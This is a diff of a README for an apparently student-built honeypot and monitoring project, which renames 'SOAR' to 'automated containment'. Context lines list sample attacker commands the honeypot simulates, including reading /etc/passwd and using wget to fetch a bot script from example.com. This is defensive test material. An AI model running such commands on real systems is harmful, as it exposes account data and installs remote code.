@@ -84,7 +84,7 @@ cat /etc/passwd
 wget http://example.com/bot.sh
 ```
 
-The commands are simulated by the VFS and scored by SOAR.
+The commands are simulated by the VFS and scored by the automated containment engine.
 
 ### 5. Run the dashboard
 
@@ -123,7 +123,7 @@ cd "C:\Users\RADZ\project io\FYP\src\cloudsentinel"
 python stress_test.py --host 127.0.0.1 --port 2222 --connections 20
 ```
 
-`127.0.0.1` is allowlisted, so SOAR will not block it. Events still go to Redis and ClickHouse, so the dashboard gets data.
+`127.0.0.1` is allowlisted, so automated containment will not block it. Events still go to Redis and ClickHouse, so the dashboard gets data.
 
 ### 7. Stop
 
